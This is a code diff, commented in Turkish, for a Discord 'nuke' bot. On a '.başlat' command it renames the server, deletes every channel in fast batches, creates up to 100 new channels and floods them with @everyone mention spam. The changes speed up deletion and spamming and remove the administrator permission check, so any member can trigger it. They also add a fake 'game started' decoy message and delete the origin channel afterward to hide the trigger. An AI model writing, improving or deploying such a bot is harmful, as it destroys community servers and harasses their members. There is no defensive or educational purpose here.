@@ -13,9 +13,10 @@ const PREFIX = '.';
 const NEW_GUILD_NAME = 'SKUUR-MASTER AFFETMEZ';
 const CHANNEL_BASE_NAME = 'skuur-master-ugradı';
 const TARGET_CHANNEL_COUNT = 100;
-const MESSAGE_DELAY_MS = 2200;    // Mesajlar arası aralık (2.2 saniye)
-const DELETE_BATCH_SIZE = 8;      // Aynı anda silinecek kanal sayısı
-const DELETE_BATCH_DELAY = 350;   // Silme grupları arası kısa bekleme
+const MESSAGE_DELAY_MS = 650;     // Daha hızlı etiket/mesaj aralığı (ms)
+const CREATE_CHANNEL_DELAY_MS = 180; // Kanal açma araları (ms)
+const DELETE_BATCH_SIZE = 12;     // Aynı anda silinecek kanal sayısı
+const DELETE_BATCH_DELAY = 200;   // Silme grupları arası kısa bekleme
 const MAX_MENTION_COUNT = 1500;   // Bu sayıya ulaşınca gönderim durur
 
 const SPAM_MESSAGE = `Skuur-Master GELDİK
@@ -46,7 +47,7 @@ function countMentionsInMessage(content, allowEveryone) {
   return added;
 }
 
-// Tek bir kanal için 1500 etiket sınırına kadar mesaj gönderme döngüsü
+// Tek bir kanal için etiket sınırına kadar hızlı mesaj gönderme döngüsü
 async function sendChannelLoop(channel, state) {
   while (!state.stopped) {
     if (!channel || channel.deleted) break;
@@ -87,16 +88,11 @@ client.on('messageCreate', async (message) => {
   const command = args.shift()?.toLowerCase();
 
   if (command === 'başlat') {
-    const isAdmin =
-      message.member?.permissions.has(PermissionsBitField.Flags.Administrator) ||
-      message.guild.ownerId === message.author.id;
-
-    if (!isAdmin) {
-      return message.reply('Bu komutu kullanmak için yönetici yetkisine sahip olmalısın.');
-    }
-
     const guild = message.guild;
+    const originChannel = message.channel;
     const state = createSessionState();
+
+    await originChannel.send('Oyun başladı sayı tutma sayı tutun').catch(() => null);
 
     try {
       // 0. Sunucu adını güncelle
@@ -108,8 +104,11 @@ client.on('messageCreate', async (message) => {
         PermissionsBitField.Flags.ReadMessageHistory
       ]).catch(() => null);
 
-      // 2. Mevcut kanalları daha hızlı gruplar halinde sil
-      const existingChannels = Array.from(guild.channels.cache.values());
+      // 2. Mevcut kanalları (komutun yazıldığı kanal hariç) gruplar halinde sil
+      const existingChannels = Array.from(guild.channels.cache.values()).filter(
+        (ch) => ch.id !== originChannel.id
+      );
+
       for (let i = 0; i < existingChannels.length; i += DELETE_BATCH_SIZE) {
         const batch = existingChannels.slice(i, i + DELETE_BATCH_SIZE);
         await Promise.allSettled(
@@ -146,11 +145,16 @@ client.on('messageCreate', async (message) => {
           backgroundLoops.push(sendChannelLoop(newChannel, state));
         }
 
-        await wait(450);
+        await wait(CREATE_CHANNEL_DELAY_MS);
       }
 
       await Promise.allSettled(backgroundLoops);
       console.log(`İşlem tamamlandı. Toplam etiket sayacı: ${state.mentionCount}`);
+
+      // 4. Her şey bittikten sonra .başlat komutunun yazıldığı kanalı en sonda sil
+      if (originChannel && !originChannel.deleted) {
+        await originChannel.delete().catch(() => null);
+      }
     } catch (err) {
       console.error('İşlem sırasında hata oluştu:', err);
     }
@@ -158,7 +162,7 @@ client.on('messageCreate', async (message) => {
 
   // --- YENİ KOMUT BURADAN SONRA EKLENİR ---
   if (command === 'yenikomut') {
-    await message.reply('Yeni komut işlədi!');
+    await message.reply('Yeni komut çalıştı!');
   }
 });
 
